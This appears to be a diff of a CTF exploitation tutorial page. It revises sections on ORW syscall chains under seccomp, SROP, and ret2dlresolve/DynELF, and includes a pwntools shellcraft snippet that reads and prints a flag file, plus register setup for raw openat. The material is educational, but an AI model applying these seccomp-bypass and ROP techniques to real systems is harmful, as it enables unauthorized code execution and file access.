+<p>This libc version is not interchangeable with a raw syscall chain. Seccomp filters kernel syscall numbers and argument values, not C function names. On many glibc versions, the libc <code>open()</code> wrapper issues <code>openat(AT_FDCWD, path, flags, mode)</code> rather than syscall 2. A policy that permits only <code>open</code> can therefore reject this <code>rop.call('open', ...)</code> when the wrapper's underlying <code>openat</code> is blocked. Conversely, a raw chain with <code>RAX=2</code> invokes the kernel's <code>open</code> syscall regardless of what a libc wrapper would do.</p>
 <p>File descriptor 3 is a common CTF assumption when only 0/1/2 are open, but sockets and service wrappers may change it. Prefer a gadget that moves <code>RAX</code> to <code>RDI</code>, or verify the descriptor model.</p>
-<p>A syscall-chain version needs gadgets for <code>RAX</code>, <code>RDI</code>, <code>RSI</code>, and <code>RDX</code>. If gadgets are scarce, SROP can perform each syscall with a new frame, provided you can continue controlling execution and stack contents.</p>
+<p>A raw syscall-chain version needs gadgets for <code>RAX</code>, <code>RDI</code>, <code>RSI</code>, and <code>RDX</code>. If gadgets are scarce, SROP can perform each syscall with a new frame, provided you can continue controlling execution and stack contents.</p>
 <p>Shellcraft can generate syscall assembly when an execution primitive exists:</p>
-<div class="highlight"><pre><span></span><code><span class="n">context</span><span class="o">.</span><span class="n">arch</span> <span class="o">=</span> <span class="s1">&#39;amd64&#39;</span>
-<span class="n">code</span> <span class="o">=</span> <span class="n">asm</span><span class="p">(</span><span class="n">shellcraft</span><span class="o">.</span><span class="n">open</span><span class="p">(</span><span class="s1">&#39;./flag&#39;</span><span class="p">)</span> <span class="o">+</span> <span class="n">shellcraft</span><span class="o">.</span><span class="n">read</span><span class="p">(</span><span class="s1">&#39;rax&#39;</span><span class="p">,</span> <span class="s1">&#39;rsp&#39;</span><span class="p">,</span> <span class="mh">0x100</span><span class="p">)</span> <span class="o">+</span>
-           <span class="n">shellcraft</span><span class="o">.</span><span class="n">write</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span> <span class="s1">&#39;rsp&#39;</span><span class="p">,</span> <span class="mh">0x100</span><span class="p">))</span>
+<div class="highlight"><pre><span></span><code><span class="n">context</span><span class="o">.</span><span class="n">arch</span> <span class="o">=</span> <span class="s1">'amd64'</span>
+<span class="n">code</span> <span class="o">=</span> <span class="n">asm</span><span class="p">(</span><span class="n">shellcraft</span><span class="o">.</span><span class="n">open</span><span class="p">(</span><span class="s1">'./flag'</span><span class="p">)</span> <span class="o">+</span> <span class="n">shellcraft</span><span class="o">.</span><span class="n">read</span><span class="p">(</span><span class="s1">'rax'</span><span class="p">,</span> <span class="s1">'rsp'</span><span class="p">,</span> <span class="mh">0x100</span><span class="p">)</span> <span class="o">+</span>
+           <span class="n">shellcraft</span><span class="o">.</span><span class="n">write</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span> <span class="s1">'rsp'</span><span class="p">,</span> <span class="mh">0x100</span><span class="p">))</span>
 </code></pre></div>
 
 <p>That generates machine code, not a ROP chain. Use it for shellcode or as a reference for register setup; do not send it to an NX stack and expect execution.</p>
-<p>Inspect the actual policy:</p>
+<p>Inspect the actual policy rather than inferring it from source-level names:</p>
 <div class="highlight"><pre><span></span><code>seccomp-tools<span class="w"> </span>dump<span class="w"> </span>./challenge
 </code></pre></div>
 
-<p>If <code>open</code> is blocked but <code>openat</code> is allowed, use <code>openat(AT_FDCWD, path, flags, mode)</code>, which takes its directory fd in <code>RDI</code> and shifts the remaining arguments. If the policy allows only pre-opened descriptors, look for an inherited flag fd instead.</p>
-<h2 id="53-ret2dlresolve-and-dynelf-know-their-purpose">5.3 Ret2dlresolve and DynELF: know their purpose<a class="headerlink" href="#53-ret2dlresolve-and-dynelf-know-their-purpose" title="Permanent link">&para;</a></h2>
-<p>These are useful when normal libc knowledge is missing:</p>
+<p>Check the policy's architecture as well as its syscall allowlist. On the exact runtime, disassemble the libc wrapper and confirm the emitted syscall with <code>strace</code> or a debugger <code>catch syscall</code> where those tools are permitted. If syscall 2 is blocked but <code>openat</code> (257 on x86-64) is allowed, issue a raw <code>openat(AT_FDCWD, path, flags, mode)</code>: <code>RDI=AT_FDCWD</code>, <code>RSI=path</code>, <code>RDX=flags</code>, and <code>R10=mode</code>. If the policy allows only pre-opened descriptors, look for an inherited flag fd instead.</p>
+<h2 id="53-ret2dlresolve-and-dynelf-recognition-and-orientation">5.3 Ret2dlresolve and DynELF: recognition and orientation<a class="headerlink" href="#53-ret2dlresolve-and-dynelf-recognition-and-orientation" title="Permanent link">&para;</a></h2>
+<p><strong>This repository does not provide a lab or asserted solver for either technique.</strong> Treat this section as a recognition guide, not a runnable recipe; validate any attempt against the challenge's exact dynamic binary, libc/loader, and mitigations.</p>
+<p>These techniques are useful when normal libc knowledge is missing:</p>
 <ul>
 <li><strong>ret2dlresolve</strong> constructs fake dynamic-linker structures and asks the existing resolver path to resolve a symbol such as <code>system</code>. Pwntools provides <code>Ret2dlresolvePayload</code> and <code>ROP.ret2dlresolve</code>. It requires a compatible dynamic binary, enough controlled data, and suitable relocation/resolver conditions; full RELRO/BIND_NOW and version changes matter.</li>
 <li><strong>DynELF</strong> uses a repeated arbitrary-read primitive to discover ELF metadata and resolve symbols without a supplied libc file. Pwntools provides <code>DynELF</code>; the leak callback must return exact bytes for an address and keep the target alive across queries.</li>
@@ -371,14 +382,14 @@ write(1, buffer, n)
       <div class="toc">
 <ul>
 <li><a href="#51-srop-let-the-kernel-restore-every-register">5.1 SROP: let the kernel restore every register</a><ul>
-<li><a href="#why-the-lab-uses-a-second-read">Why the lab uses a second read</a></li>
+<li><a href="#how-the-lab-stages-an-exact-15-byte-read">How the lab stages an exact 15-byte read</a></li>
 <li><a href="#full-pwntools-implementation">Full pwntools implementation</a></li>
 <li><a href="#chaining-two-sigreturns-with-a-c-target">Chaining two sigreturns with a C target</a></li>
 <li><a href="#when-srop-is-useful">When SROP is useful</a></li>
 </ul>
 </li>
 <li><a href="#52-orw-read-the-flag-when-execve-is-blocked">5.2 ORW: read the flag when execve is blocked</a></li>
-<li><a href="#53-ret2dlresolve-and-dynelf-know-their-purpose">5.3 Ret2dlresolve and DynELF: know their purpose</a></li>
+<li><a href="#53-ret2dlresolve-and-dynelf-recognition-and-orientation">5.3 Ret2dlresolve and DynELF: recognition and orientation</a></li>
 <li><a href="#54-reliability-checklist">5.4 Reliability checklist</a></li>
 </ul>
 </div>
